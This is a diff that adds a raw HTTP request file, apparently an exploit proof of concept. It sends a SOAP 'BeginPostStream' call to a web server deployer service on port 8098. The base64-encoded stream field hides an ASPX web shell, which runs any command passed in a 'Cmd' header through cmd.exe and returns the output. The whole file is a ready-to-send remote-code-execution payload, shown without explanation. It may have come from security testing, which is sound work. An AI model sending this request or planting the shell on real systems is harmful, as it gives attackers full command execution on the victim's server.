@@ -1,0 +1,9 @@
+POST /App/mservice HTTP/1.1
+Host: 127.0.0.1:8098
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://tempuri.org/IWebServerDeployer/BeginPostStream"
+User-Agent: Mozilla/5.0
+Connection: close
+Content-Length: 996
+
+<?xml version="1.0" encoding="utf-8"?><s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/"><s:Body><BeginPostStream xmlns="http://tempuri.org/"><stream>PCVAIFBhZ2UgTGFuZ3VhZ2U9IkMjIiAlPgo8JUAgSW1wb3J0IE5hbWVzcGFjZT0iU3lzdGVtLkRpYWdub3N0aWNzIiAlPgo8c2NyaXB0IHJ1bmF0PSJzZXJ2ZXIiPgp2b2lkIFBhZ2VfTG9hZCgpIHsKICAgIHN0cmluZyBjbWQgPSBSZXF1ZXN0LkhlYWRlcnNbIkNtZCJdOwogICAgaWYgKHN0cmluZy5Jc051bGxPckVtcHR5KGNtZCkpIHsgUmVzcG9uc2UuV3JpdGUoIkszLVdDRi1SQ0UiKTsgcmV0dXJuOyB9CiAgICB2YXIgcHNpID0gbmV3IFByb2Nlc3NTdGFydEluZm8oImNtZC5leGUiLCAiL2MgIiArIGNtZCkgeyBSZWRpcmVjdFN0YW5kYXJkT3V0cHV0ID0gdHJ1ZSwgUmVkaXJlY3RTdGFuZGFyZEVycm9yID0gdHJ1ZSwgVXNlU2hlbGxFeGVjdXRlID0gZmFsc2UsIENyZWF0ZU5vV2luZG93ID0gdHJ1ZSB9OwogICAgdmFyIHAgPSBQcm9jZXNzLlN0YXJ0KHBzaSk7CiAgICBzdHJpbmcgbyA9IHAuU3RhbmRhcmRPdXRwdXQuUmVhZFRvRW5kKCkgKyBwLlN0YW5kYXJkRXJyb3IuUmVhZFRvRW5kKCk7CiAgICBwLldhaXRGb3JFeGl0KCk7CiAgICBSZXNwb25zZS5Xcml0ZSgiS0RfV0NGX1JDRVsiICsgbyArICJdIik7Cn0KPC9zY3JpcHQ+</stream></BeginPostStream></s:Body></s:Envelope>
